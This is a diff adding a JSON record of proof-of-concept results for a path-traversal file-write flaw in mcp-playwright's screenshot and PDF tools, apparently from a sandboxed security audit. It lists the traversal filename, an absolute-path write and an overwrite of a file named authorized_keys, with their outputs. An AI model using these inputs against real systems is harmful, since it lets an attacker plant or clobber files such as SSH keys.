@@ -1,0 +1,26 @@
+{
+  "finding": "EPI-EXT-PW-PATHWRITE-001",
+  "target": "executeautomation/mcp-playwright :: src/tools/browser/screenshot.ts,output.ts",
+  "sandbox": "/tmp/multica-task-1653926206/pw-poc-Haf9Jx/downloads",
+  "oob": "/tmp/multica-task-1653926206/pw-poc-Haf9Jx/oob_zone",
+  "attack_a_screenshot_name_traversal": {
+    "evilName": "../oob_zone/planted_by_screenshot",
+    "response": "Screenshot saved to: ../../../../tmp/multica-task-1653926206/pw-poc-Haf9Jx/oob_zone/planted_by_screenshot-2026-09-29T21-21-02-872Z.png",
+    "file_written_outside_sandbox": true,
+    "escaped_path": "/tmp/multica-task-1653926206/pw-poc-Haf9Jx/oob_zone/planted_by_screenshot-2026-09-29T21-21-02-872Z.png"
+  },
+  "attack_b_pdf_absolute_filename": {
+    "absTarget": "/tmp/multica-task-1653926206/pw-poc-Haf9Jx/oob_zone/planted_by_pdf.pdf",
+    "response": "Saved page as PDF: /tmp/multica-task-1653926206/pw-poc-Haf9Jx/oob_zone/planted_by_pdf.pdf",
+    "file_written_outside_sandbox": true,
+    "bytes": 5728
+  },
+  "attack_c_overwrite_victim": {
+    "victim": "/tmp/multica-task-1653926206/pw-poc-Haf9Jx/oob_zone/authorized_keys",
+    "response": "Saved page as PDF: /tmp/multica-task-1653926206/pw-poc-Haf9Jx/oob_zone/authorized_keys",
+    "victim_before_first16": "ORIGINAL-CONTENT",
+    "victim_after_first16": "%PDF-1.4\n%����\n1",
+    "overwritten": true
+  },
+  "verdict": "VULNERABLE"
+}
